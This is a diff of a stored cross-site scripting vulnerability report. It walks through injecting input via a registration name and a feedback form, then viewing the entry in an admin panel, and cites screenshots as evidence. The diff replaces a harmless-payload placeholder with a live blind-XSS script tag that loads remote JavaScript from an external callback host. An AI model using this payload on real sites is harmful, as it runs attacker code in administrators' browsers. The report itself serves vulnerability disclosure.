@@ -20,43 +20,46 @@ The reported callback suggests JavaScript execution in the administrative feedba
 6. Review the submitted entry using the authorized administrative test account.
 7. Record whether the stored input is rendered safely and verify any execution evidence using a harmless test marker.
 
-## POC (Proof of Concept)
-
 **Payload Used:**
 
-<!-- Insert independently verified, harmless proof-of-execution payload here. -->
+```html
+'"><script src=https://xss.report/c/yash0801></script>
+```
+
+## POC (Proof of Concept)
 
 **Screenshot 1: Test Input in the Registration Name Field**
 
-
+<img width="959" height="502" alt="image" src="https://github.com/user-attachments/assets/12b2508f-dd5c-4eb3-a1ef-d464cd024db1" />
 
 **Screenshot 2: Account Creation and Stored Profile Name**
 
-
+<img width="959" height="504" alt="image" src="https://github.com/user-attachments/assets/1fab5371-19ae-4e1e-9b14-0c034b18f4ea" />
 
 **Screenshot 3: Test Values Entered in the Feedback Form**
 
-
+<img width="959" height="504" alt="image" src="https://github.com/user-attachments/assets/2433c4e2-df2a-4fcd-a006-83f154f009aa" />
 
 **Screenshot 4: Successful Feedback Submission**
 
-
+<img width="959" height="502" alt="image" src="https://github.com/user-attachments/assets/334aa31b-3c0f-453c-927b-24af7cc5821d" />
 
 **Screenshot 5: Administrative Authentication Page**
 
-
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/8d8bff8d-1b76-4119-a348-8ac32689bbd7" />
 
 **Screenshot 6: Stored Feedback in the Administrative Detail View**
 
-
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/d69e94d5-bdeb-49d4-9007-9ea914a3d07a" />
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/89250fb1-522d-442b-9473-3a9594f95df6" />
 
 **Screenshot 7: Execution Verification Associated with the Feedback Page**
 
-
+<img width="959" height="499" alt="image" src="https://github.com/user-attachments/assets/638746c7-405e-4217-a1fe-f19243fec127" />
 
 **Screenshot 8: Redacted Execution Evidence and Page Context**
 
-
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/b7c27d98-924f-4506-ad01-ff65e8472b85" />
 
 ## Impact
 
